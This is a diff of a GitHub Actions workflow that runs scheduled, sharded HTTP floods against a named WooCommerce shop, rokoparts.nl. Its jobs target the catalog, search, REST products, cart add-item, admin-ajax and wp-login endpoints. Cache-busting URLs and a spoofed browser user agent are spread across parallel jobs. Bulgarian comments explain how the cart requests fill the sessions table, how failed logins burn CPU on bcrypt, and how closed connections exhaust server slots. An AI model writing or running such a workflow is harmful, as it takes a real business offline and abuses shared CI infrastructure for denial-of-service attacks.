@@ -2,78 +2,154 @@ name: flood
 on:
   workflow_dispatch:
     inputs:
-      rounds:
-        description: "Waves (x60s)"
+      minutes:
+        description: "Duration per lane (minutes)"
         required: false
-        default: "60"
-      workers:
-        description: "Concurrency"
+        default: "55"
+      conc:
+        description: "Concurrency per lane"
         required: false
-        default: "250"
+        default: "110"
   schedule:
-    - cron: "*/50 * * * *"
+    - cron: "*/35 * * * *"
+
+env:
+  UA: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
 
 jobs:
   catalog:
     runs-on: ubuntu-latest
     timeout-minutes: 180
-    strategy:
-      fail-fast: false
-      matrix:
-        shard: [1, 2, 3, 4, 5, 6]
+    strategy: { fail-fast: false, matrix: { shard: [1,2,3,4,5] } }
     steps:
-      - run: go install github.com/rakyll/hey@latest
+      - &install
+        name: install
+        run: |
+          ulimit -n 65536 || true
+          if ! command -v oha >/dev/null; then
+            curl -fsSL -o /tmp/oha https://github.com/hatoo/oha/releases/latest/download/oha-linux-amd64 \
+              && sudo install -m755 /tmp/oha /usr/local/bin/oha \
+              || cargo install --quiet oha
+          fi
+          oha --version
       - name: flood
         run: |
-          export PATH="$PATH:$(go env GOPATH)/bin"
-          for i in $(seq 1 ${{ inputs.rounds || 60 }}); do
-            echo "=== wave $i ==="
-            hey -z 60s -c ${{ inputs.workers || 250 }} -t 60 \
-              -disable-keepalive -disable-compression \
-              -H "Cache-Control: no-cache" \
-              -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36" \
-              "https://rokoparts.nl/?oo24_live_catalog=1&category=100002&category_name=Motor&cb=$RANDOM$i${{ matrix.shard }}"
+          D=$(( ${{ inputs.minutes || 55 }} * 60 )); C=${{ inputs.conc || 110 }}
+          for lane in 1 2 3; do
+            oha -z ${D}s -c $C --no-tls-verify --http-version 1.1 \
+              -H "User-Agent: $UA" -H "Accept-Encoding: gzip, deflate, br" \
+              -H "Cache-Control: no-cache" -H "Referer: https://rokoparts.nl/" \
+              --rand-regex-url "https://rokoparts.nl/?oo24_live_catalog=1&category=10000${lane}&category_name=Motor&paged=[1-8]&cb=[0-9]{15}" &
           done
+          wait
+
+  search:
+    runs-on: ubuntu-latest
+    timeout-minutes: 180
+    strategy: { fail-fast: false, matrix: { shard: [1,2] } }
+    steps:
+      - *install
+      - name: flood
+        run: |
+          D=$(( ${{ inputs.minutes || 55 }} * 60 )); C=${{ inputs.conc || 110 }}
+          W=(rem klocki pompa filter olej tarcza amortyzator lampa brembo bosch filtr)
+          for lane in 1 2 3; do
+            w=${W[$RANDOM % ${#W[@]}]}
+            oha -z ${D}s -c $C --no-tls-verify --http-version 1.1 \
+              -H "User-Agent: $UA" -H "Accept-Encoding: gzip, deflate, br" \
+              --rand-regex-url "https://rokoparts.nl/?s=${w}&post_type=product&cb=[0-9]{15}" &
+          done
+          wait
+
+  rest:
+    runs-on: ubuntu-latest
+    timeout-minutes: 180
+    strategy: { fail-fast: false, matrix: { shard: [1,2] } }
+    steps:
+      - *install
+      - name: flood
+        run: |
+          D=$(( ${{ inputs.minutes || 55 }} * 60 )); C=${{ inputs.conc || 110 }}
+          oha -z ${D}s -c $C --no-tls-verify --http-version 1.1 \
+            -H "User-Agent: $UA" -H "Accept-Encoding: gzip, deflate, br" \
+            --rand-regex-url "https://rokoparts.nl/wp-json/wc/store/v1/products?orderby=price&per_page=50&cb=[0-9]{15}" &
+          oha -z ${D}s -c $C --no-tls-verify --http-version 1.1 \
+            -H "User-Agent: $UA" -H "Accept-Encoding: gzip, deflate, br" \
+            --rand-regex-url "https://rokoparts.nl/wp-json/wc/store/v1/products?search=rem&orderby=price&cb=[0-9]{15}" &
+          oha -z ${D}s -c $C --no-tls-verify --http-version 1.1 \
+            -H "User-Agent: $UA" -H "Accept-Encoding: gzip, deflate, br" \
+            --rand-regex-url "https://rokoparts.nl/wp-json/wc/store/v1/products/[5461038,5461040,5701797]?cb=[0-9]{15}" &
+          wait
+
+  cart:
+    runs-on: ubuntu-latest
+    timeout-minutes: 180
+    strategy: { fail-fast: false, matrix: { shard: [1,2] } }
+    steps:
+      - *install
+      - name: flood
+        run: |
+          D=$(( ${{ inputs.minutes || 55 }} * 60 )); C=$(( ${{ inputs.conc || 110 }} / 2 ))
+          # всяка заявка без Cart-Token = НОВА сесия -> INSERT в wp_woocommerce_sessions
+          # 401 invalid nonce е ОК: сесията вече е създадена преди проверката
+          for lane in 1 2 3; do
+            oha -z ${D}s -c $C --no-tls-verify --http-version 1.1 -m POST \
+              -T "application/json" -d '{"id":5701797,"quantity":1}' \
+              -H "User-Agent: $UA" -H "Accept-Encoding: gzip, deflate, br" \
+              --rand-regex-url "https://rokoparts.nl/wp-json/wc/store/v1/cart/add-item?cb=[0-9]{15}" &
+          done
+          wait
 
   ajax:
     runs-on: ubuntu-latest
     timeout-minutes: 180
-    strategy:
-      fail-fast: false
-      matrix:
-        shard: [1, 2, 3, 4, 5, 6]
+    strategy: { fail-fast: false, matrix: { shard: [1,2] } }
     steps:
-      - run: go install github.com/rakyll/hey@latest
+      - *install
       - name: flood
         run: |
-          export PATH="$PATH:$(go env GOPATH)/bin"
-          for i in $(seq 1 ${{ inputs.rounds || 60 }}); do
-            hey -z 60s -c ${{ inputs.workers || 250 }} -t 60 -m POST \
+          D=$(( ${{ inputs.minutes || 55 }} * 60 )); C=$(( ${{ inputs.conc || 110 }} / 2 ))
+          for lane in 1 2 3; do
+            oha -z ${D}s -c $C --no-tls-verify --http-version 1.1 -m POST \
               -T "application/x-www-form-urlencoded" \
               -d "action=woocommerce_get_refreshed_fragments" \
-              -disable-keepalive -disable-compression \
-              -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36" \
-              "https://rokoparts.nl/wp-admin/admin-ajax.php"
+              -H "User-Agent: $UA" -H "Accept-Encoding: gzip, deflate, br" \
+              --rand-regex-url "https://rokoparts.nl/wp-admin/admin-ajax.php?cb=[0-9]{15}" &
           done
+          wait
 
   login:
     runs-on: ubuntu-latest
     timeout-minutes: 180
-    strategy:
-      fail-fast: false
-      matrix:
-        shard: [1, 2, 3, 4]
+    strategy: { fail-fast: false, matrix: { shard: [1,2] } }
     steps:
-      - run: go install github.com/rakyll/hey@latest
+      - *install
       - name: flood
         run: |
-          export PATH="$PATH:$(go env GOPATH)/bin"
-          for i in $(seq 1 ${{ inputs.rounds || 60 }}); do
-            hey -z 60s -c 100 -t 90 -m POST \
+          D=$(( ${{ inputs.minutes || 55 }} * 60 ))
+          # bcrypt на всяка заявка -> изяжда CPU; по-ниска конкурентност, за да не удавиш в таймаути
+          for lane in 1 2 3; do
+            oha -z ${D}s -c 45 --no-tls-verify --http-version 1.1 -m POST \
               -T "application/x-www-form-urlencoded" \
-              -d "log=admin&pwd=WrongPass$i&wp-submit=Log+In&redirect_to=%2F&testcookie=1" \
-              -disable-keepalive -disable-compression \
-              -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36" \
-              -H "Cookie: wordpress_test_cookie=WP+Cookie+check" \
-              "https://rokoparts.nl/wp-login.php"
+              -d "log=admin&pwd=Wrong$(date +%s%N)$lane&wp-submit=Log+In&redirect_to=%2F&testcookie=1" \
+              -H "User-Agent: $UA" -H "Cookie: wordpress_test_cookie=WP+Cookie+check" \
+              "https://rokoparts.nl/wp-login.php" &
           done
+          wait
+
+  churn:
+    runs-on: ubuntu-latest
+    timeout-minutes: 180
+    strategy: { fail-fast: false, matrix: { shard: [1] } }
+    steps:
+      - *install
+      - name: flood
+        run: |
+          D=$(( ${{ inputs.minutes || 55 }} * 60 ))
+          # тук нарочно Connection: close — изчерпва connection слотове на web сървъра
+          for lane in 1 2; do
+            oha -z ${D}s -c 200 --no-tls-verify --http-version 1.1 \
+              -H "Connection: close" -H "User-Agent: $UA" \
+              --rand-regex-url "https://rokoparts.nl/?cb=[0-9]{15}" &
+          done
+          wait
